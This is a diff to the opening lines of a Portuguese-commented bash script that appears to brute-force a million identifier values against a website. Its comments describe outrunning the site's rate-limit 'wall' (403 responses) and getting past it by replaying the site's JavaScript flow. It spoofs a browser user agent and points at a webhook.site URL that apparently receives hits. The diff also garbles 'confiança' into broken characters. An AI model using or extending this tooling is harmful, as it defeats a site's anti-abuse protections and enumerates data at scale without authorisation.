@@ -1,6 +1,6 @@
 #!/usr/bin/env bash
 # sweep5e - ENGINE DE CICLOS pro modelo de muro (provado no artifact do s5d run1 job0):
-#   fast+ (P16/pacing 0.15) queima ~2250 draws de confiança -> WALL (403 tudo)
+#   fast+ (P16/pacing 0.15) queima ~2250 draws de confian├ºa -> WALL (403 tudo)
 #   -> WALL se cura sozinho em ~15-20min (tempo) ou via wallbreak (fluxo JS exato + sleep3)
 #   -> retoma fast+. Log por lote + FINAL cumulativo + dump on hit + artifact.
 set -u
@@ -10,7 +10,7 @@ UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Ge
 WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad"
 OUT=/tmp/rvgs5e; mkdir -p "$OUT"
 IDX="${1:-0}"
-PFXS=(6b181bf0 6b181c03 6b17beec)
+PFXS=(6b181c03 6b181c03 6b181c03)
 PFX="${PFXS[$IDX]}"
 N=1000000
 TBUDGET=2750
